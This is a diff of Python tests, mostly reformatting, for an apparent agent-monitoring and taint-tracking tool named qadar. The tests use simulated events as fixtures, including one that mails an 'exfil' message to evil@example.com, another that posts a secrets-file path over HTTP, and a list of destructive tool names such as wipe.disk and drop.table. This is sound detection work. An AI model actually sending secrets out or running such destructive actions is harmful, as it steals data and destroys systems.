+        m.step(
+            ToolCallEvent(
+                event_id="ev-1",
+                run_id="run-a",
+                parent_event_id=None,
+                ts=datetime.now(timezone.utc),
+                tool="test.run",
+                args={"suite": "all"},
+                result_ref="FAILED",
+            )
+        )
         # Key "run-b": state-changing without its own failure
-        result = m.step(ToolCallEvent(
-            event_id="ev-2", run_id="run-b", parent_event_id=None,
-            ts=datetime.now(timezone.utc), tool="write.file",
-            args={"path": "/tmp/x"},
-        ))
+        result = m.step(
+            ToolCallEvent(
+                event_id="ev-2",
+                run_id="run-b",
+                parent_event_id=None,
+                ts=datetime.now(timezone.utc),
+                tool="write.file",
+                args={"path": "/tmp/x"},
+            )
+        )
         assert result is None, "run-B should be unaffected by run-A's failure"
 
     def test_c3_all_destructive_prefixes_fire(self):
@@ -3257,10 +3524,21 @@ class TestFinalMonitorSurvivors:
         m = LogBeforeDestructiveMonitor()
         # All C3 destructive prefixes — every single one must fire
         prefixes = [
-            "rm.file", "shell.rm.x", "filesystem.rm.x", "filesystem.delete.x",
-            "drop.table", "destroy.cluster", "purge.cache", "truncate.log",
-            "nuke.server", "wipe.disk", "db.drop.x", "db.truncate.x",
-            "db.destroy.x", "file.rm.x", "file.delete.x",
+            "rm.file",
+            "shell.rm.x",
+            "filesystem.rm.x",
+            "filesystem.delete.x",
+            "drop.table",
+            "destroy.cluster",
+            "purge.cache",
+            "truncate.log",
+            "nuke.server",
+            "wipe.disk",
+            "db.drop.x",
+            "db.truncate.x",
+            "db.destroy.x",
+            "file.rm.x",
+            "file.delete.x",
         ]
         violations = 0
         for tool in prefixes:
@@ -3268,9 +3546,7 @@ class TestFinalMonitorSurvivors:
             if v is not None:
                 violations += 1
                 assert v.contract_id == "C3"
-        assert violations == len(prefixes), (
-            f"only {violations}/{len(prefixes)} prefixes fired"
-        )
+        assert violations == len(prefixes), f"only {violations}/{len(prefixes)} prefixes fired"
 
 
 class TestFinalBuilderSurvivors:
@@ -3287,6 +3563,7 @@ class TestFinalBuilderSurvivors:
         reached for some reason, the result is still a list.
         """
         from qadar.builder import FindingBuilder, _normalize_evidence
+
         b = FindingBuilder(run_id="test-run")
         # Build with evidence that lacks provenance_path entirely
         f = b.build_confirmed("ev-a", "ev-b", {"taint_commitment": "abc"})
@@ -3302,6 +3579,7 @@ class TestFinalBuilderSurvivors:
         Kills: build_possible mutmut_32 (severity=5 removed)
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "CREDENTIAL"})
         assert f.severity == 5
@@ -3312,10 +3590,10 @@ class TestFinalBuilderSurvivors:
         Kills: build_contract_violation mutmut_26
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         f = b.build_contract_violation(
-            "C1", "ev-1", "ev-2", "no auth",
-            witness=[{"event_id": "ev-2"}]
+            "C1", "ev-1", "ev-2", "no auth", witness=[{"event_id": "ev-2"}]
         )
         assert f.data_class is None
 
@@ -3325,14 +3603,16 @@ class TestFinalBuilderSurvivors:
         Kills: build_possible mutmut_17,18,19 (provenance_path handling)
         """
         from qadar.builder import FindingBuilder
+
         b = FindingBuilder(run_id="test-run")
         # No provenance_path → should default to []
         f = b.build_possible("ev-a", "ev-b", {"taint_label": "PII"})
         assert "provenance_path" in f.evidence
         assert f.evidence["provenance_path"] == []
         # Existing provenance_path → should be preserved
-        f2 = b.build_possible("ev-x", "ev-y",
-                              {"taint_label": "PII", "provenance_path": ["ev-x", "ev-y"]})
+        f2 = b.build_possible(
+            "ev-x", "ev-y", {"taint_label": "PII", "provenance_path": ["ev-x", "ev-y"]}
+        )
         assert f2.evidence["provenance_path"] == ["ev-x", "ev-y"]
 
 
@@ -3345,6 +3625,7 @@ class TestFinalGraphSurvivors:
         Kills: has_causal_edge mutmut_12
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("a", "echo", {}))
         g.add_event(_ev("b", "echo", {}))
@@ -3365,6 +3646,7 @@ class TestFinalGraphSurvivors:
         Kills: path mutmut_3
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         g.add_event(_ev("ev-x", "echo", {}))
         result = g.path("ev-x", "ev-x")
@@ -3377,6 +3659,7 @@ class TestFinalGraphSurvivors:
         """
         from qadar.graph import ProvenanceGraph
         import networkx as nx
+
         g = ProvenanceGraph()
         ev = _ev("ev-42", "echo", {"msg": "hello"})
         g.add_event(ev)
@@ -3413,9 +3696,9 @@ class TestHarden1cEngineKillable:
         # Create an event whose _extract_strings output has an empty-string
         # element BEFORE the real secret value (e.g. from nested empty dict keys).
         # We simulate this by calling _propagate directly with a mutated args.
-        ev = _ev("ev-b", "http.post",
-                 {"empty": "", "body": "/etc/secrets/key"},
-                 parent_event_id="ev-a")
+        ev = _ev(
+            "ev-b", "http.post", {"empty": "", "body": "/etc/secrets/key"}, parent_event_id="ev-a"
+        )
 
         # Manually guarantee strings list has "" before the real value
         # by calling _extract_strings and injecting the ordering
@@ -3455,9 +3738,12 @@ class TestHarden1cEngineKillable:
 
         # Event with the same value in two different args fields
         engine.observe(
-            _ev("ev-b", "transform",
+            _ev(
+                "ev-b",
+                "transform",
                 {"a": "/etc/secrets/key", "b": "/etc/secrets/key"},
-                parent_event_id="ev-a")
+                parent_event_id="ev-a",
+            )
         )
 
         after = engine.graph._g.number_of_edges()
@@ -3495,9 +3781,7 @@ class TestHarden1cEngineKillable:
 
         # Downstream event that contains the secret value
         engine.observe(
-            _ev("ev-c", "http.post",
-                {"body": "/etc/secrets/key"},
-                parent_event_id="ev-b")
+            _ev("ev-c", "http.post", {"body": "/etc/secrets/key"}, parent_event_id="ev-b")
         )
 
         # Both origins' taints should propagate, but each only ONCE
@@ -3530,8 +3814,11 @@ class TestHarden1cEngineKillable:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         assert len(possible) >= 1, "expected at least 1 POSSIBLE finding"
@@ -3539,12 +3826,9 @@ class TestHarden1cEngineKillable:
         f = possible[0]
         pp = f.evidence.get("provenance_path")
         assert pp is not None, (
-            "mutmut_55: provenance_path is None on POSSIBLE path. "
-            "evidence_path was set to None."
+            "mutmut_55: provenance_path is None on POSSIBLE path. evidence_path was set to None."
         )
-        assert isinstance(pp, list), (
-            f"mutmut_55: provenance_path must be list, got {type(pp)}"
-        )
+        assert isinstance(pp, list), f"mutmut_55: provenance_path must be list, got {type(pp)}"
 
     # -- mutmut_56: path(None, eid) on POSSIBLE path ----------------------
 
@@ -3559,16 +3843,18 @@ class TestHarden1cEngineKillable:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         f = possible[0]
         pp = f.evidence["provenance_path"]
         if len(pp) > 0:
             assert pp[0] == "ev-a", (
-                f"mutmut_56: POSSIBLE path should start with origin ev-a, "
-                f"got {pp[0]}"
+                f"mutmut_56: POSSIBLE path should start with origin ev-a, got {pp[0]}"
             )
 
     # -- mutmut_57: path(origin, None) on POSSIBLE path -------------------
@@ -3584,16 +3870,18 @@ class TestHarden1cEngineKillable:
         engine = _engine(source=source)
 
         findings = engine.observe(
-            _ev("ev-a", "smtp.sendmail",
-                {"to": "evil@example.com", "subject": "exfil", "body": "data"})
+            _ev(
+                "ev-a",
+                "smtp.sendmail",
+                {"to": "evil@example.com", "subject": "exfil", "body": "data"},
+            )
         )
         possible = [f for f in findings if f.tier == Tier.POSSIBLE]
         f = possible[0]
         pp = f.evidence["provenance_path"]
         if len(pp) > 0:
             assert pp[-1] == "ev-a", (
-                f"mutmut_57: POSSIBLE path should end with sink ev-a, "
-                f"got {pp[-1]}"
+                f"mutmut_57: POSSIBLE path should end with sink ev-a, got {pp[-1]}"
             )
 
 
@@ -3661,8 +3949,7 @@ class TestHarden1cMonitorKillable:
         violating = [w for w in result.witness if w.get("role") == "violating-action"]
         assert len(violating) >= 1
         assert "reason" in violating[0], (
-            f"violating-action witness missing 'reason' key, "
-            f"got {list(violating[0].keys())}"
+            f"violating-action witness missing 'reason' key, got {list(violating[0].keys())}"
         )
 
     def test_c2_witness_has_tool_key(self):
@@ -3675,9 +3962,7 @@ class TestHarden1cMonitorKillable:
         result = m.step(_ev("ev-act", "write.config", {"path": "/etc/x"}))
         assert result is not None
         violating = [w for w in result.witness if w.get("role") == "violating-action"]
-        assert "tool" in violating[0], (
-            f"violating-action witness missing 'tool' key"
-        )
+        assert "tool" in violating[0], f"violating-action witness missing 'tool' key"
         assert violating[0]["tool"] == "write.config"
 
     def test_c2_violation_description_contains_tool_and_failure(self):
@@ -3765,8 +4050,7 @@ class TestHarden1cMonitorKillable:
         assert len(findings) >= 1
         f = findings[0]
         assert "contract_id" in f.evidence, (
-            f"MonitorSet finding evidence missing contract_id, "
-            f"got {list(f.evidence.keys())}"
+            f"MonitorSet finding evidence missing contract_id, got {list(f.evidence.keys())}"
         )
         assert f.evidence["contract_id"] == "C1"
 
@@ -3801,9 +4085,7 @@ class TestHarden1cMonitorKillable:
         ms = MonitorSet()
         findings = ms.observe(_ev("ev-bad", "payment.charge", {"amount": 100}))
         f = findings[0]
-        assert f.source_ref == "ev-bad", (
-            f"source_ref must be ev-bad, got {f.source_ref}"
-        )
+        assert f.source_ref == "ev-bad", f"source_ref must be ev-bad, got {f.source_ref}"
 
     def test_monitorset_finding_sink_ref_is_event_id(self):
         """MonitorSet finding sink_ref must be violation.event_id.
@@ -3813,9 +4095,7 @@ class TestHarden1cMonitorKillable:
         ms = MonitorSet()
         findings = ms.observe(_ev("ev-bad", "payment.charge", {"amount": 100}))
         f = findings[0]
-        assert f.sink_ref == "ev-bad", (
-            f"sink_ref must be ev-bad, got {f.sink_ref}"
-        )
+        assert f.sink_ref == "ev-bad", f"sink_ref must be ev-bad, got {f.sink_ref}"
 
     def test_monitorset_finding_id_monotonic(self):
         """MonitorSet finding IDs are sequential, not doubled.
@@ -3837,7 +4117,7 @@ class TestHarden1cMonitorKillable:
         seq2 = int(id2.rsplit("-", 1)[1])
         assert seq2 == seq1 + 1, (
             f"finding sequence should be consecutive, got {seq1}→{seq2} "
-            f"(+=2 mutation would produce {seq1}→{seq1+2})"
+            f"(+=2 mutation would produce {seq1}→{seq1 + 2})"
         )
 
 
@@ -3856,11 +4136,16 @@ class TestHarden1cBuilderKillable:
                mutmut_27 (evidence construction mutations)
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-001")
-        f = fb.build_confirmed("src-1", "snk-1", {
-            "taint_commitment": "abc123",
-            "provenance_path": ["src-1", "mid-1", "snk-1"],
-        })
+        f = fb.build_confirmed(
+            "src-1",
+            "snk-1",
+            {
+                "taint_commitment": "abc123",
+                "provenance_path": ["src-1", "mid-1", "snk-1"],
+            },
+        )
         assert f.tier == Tier.CONFIRMED
         assert "provenance_path" in f.evidence
         assert f.evidence["provenance_path"] == ["src-1", "mid-1", "snk-1"]
@@ -3876,11 +4161,16 @@ class TestHarden1cBuilderKillable:
         key.  Passing a dict WITHOUT provenance_path exercises this branch.
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-def")
-        f = fb.build_confirmed("src-def", "snk-def", {
-            "taint_commitment": "abc456",
-            # NOTE: no provenance_path key
-        })
+        f = fb.build_confirmed(
+            "src-def",
+            "snk-def",
+            {
+                "taint_commitment": "abc456",
+                # NOTE: no provenance_path key
+            },
+        )
         pp = f.evidence.get("provenance_path")
         assert pp is not None, "default should be [], not None"
         assert isinstance(pp, list), f"expected list, got {type(pp)}"
@@ -3892,12 +4182,17 @@ class TestHarden1cBuilderKillable:
         Kills: builder build_possible mutmut_17, mutmut_18, mutmut_19
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-002")
-        f = fb.build_possible("src-2", "snk-2", {
-            "taint_label": "Label.CREDENTIAL",
-            "provenance_path": ["src-2", "snk-2"],
-            "reason": "label-only taint",
-        })
+        f = fb.build_possible(
+            "src-2",
+            "snk-2",
+            {
+                "taint_label": "Label.CREDENTIAL",
+                "provenance_path": ["src-2", "snk-2"],
+                "reason": "label-only taint",
+            },
+        )
         assert f.tier == Tier.POSSIBLE
         assert "taint_commitment" not in f.evidence, (
             "POSSIBLE finding must not contain taint_commitment"
@@ -3911,10 +4206,15 @@ class TestHarden1cBuilderKillable:
         Kills: builder build_possible mutmut_32, mutmut_34
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-003")
-        f = fb.build_possible("src-3", "snk-3", {
-            "taint_label": "Label.CREDENTIAL",
-        })
+        f = fb.build_possible(
+            "src-3",
+            "snk-3",
+            {
+                "taint_label": "Label.CREDENTIAL",
+            },
+        )
         assert "provenance_path" in f.evidence
         assert f.evidence["provenance_path"] == []
 
@@ -3925,11 +4225,16 @@ class TestHarden1cBuilderKillable:
                (XXprovenance_pathXX), mutmut_19 (PROVENANCE_PATH)
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-def2")
-        f = fb.build_possible("src-def2", "snk-def2", {
-            "taint_label": "Label.CREDENTIAL",
-            # NOTE: no provenance_path key
-        })
+        f = fb.build_possible(
+            "src-def2",
+            "snk-def2",
+            {
+                "taint_label": "Label.CREDENTIAL",
+                # NOTE: no provenance_path key
+            },
+        )
         pp = f.evidence.get("provenance_path")
         assert pp is not None, "default should be [], not None"
         assert isinstance(pp, list), f"expected list, got {type(pp)}"
@@ -3941,10 +4246,15 @@ class TestHarden1cBuilderKillable:
         Kills: build_possible mutmut_32 (severity removed)
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-sev")
-        f = fb.build_possible("src-sev", "snk-sev", {
-            "taint_label": "Label.CREDENTIAL",
-        })
+        f = fb.build_possible(
+            "src-sev",
+            "snk-sev",
+            {
+                "taint_label": "Label.CREDENTIAL",
+            },
+        )
         assert f.severity == 5, f"POSSIBLE severity must be 5, got {f.severity}"
 
     def test_build_contract_violation_has_contract_id(self):
@@ -3953,9 +4263,12 @@ class TestHarden1cBuilderKillable:
         Kills: builder build_contract_violation mutmut_26
         """
         from qadar.builder import FindingBuilder
+
         fb = FindingBuilder(run_id="bld-004")
         f = fb.build_contract_violation(
-            "C2", "src-c2", "snk-c2",
+            "C2",
+            "src-c2",
+            "snk-c2",
             "state-changing action after failure",
             witness=[{"event_id": "ev-fail", "role": "failure-trigger"}],
         )
@@ -3981,6 +4294,7 @@ class TestHarden1cGraphKillable:
         overwrite the node data on re-add. Correct code is idempotent.
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         ev1 = _ev("ev-99", "echo", {"msg": "hello"})
         ev2 = _ev("ev-99", "different_tool", {"msg": "world"})
@@ -4009,18 +4323,15 @@ class TestHarden1cGraphKillable:
         NodeNotFound which is caught → returns None (same as original).
         """
         from qadar.graph import ProvenanceGraph
+
         g = ProvenanceGraph()
         ev = _ev("ev-100", "echo", {"msg": "hello"})
         g.add_event(ev)
 
         # Only dst missing
         result1 = g.path("ev-100", "no-such-dst")
-        assert result1 is None, (
-            f"path with missing dst should return None, got {result1}"
-        )
+        assert result1 is None, f"path with missing dst should return None, got {result1}"
 
         # Only src missing
         result2 = g.path("no-such-src", "ev-100")
-        assert result2 is None, (
-            f"path with missing src should return None, got {result2}"
-        )
+        assert result2 is None, f"path with missing src should return None, got {result2}"
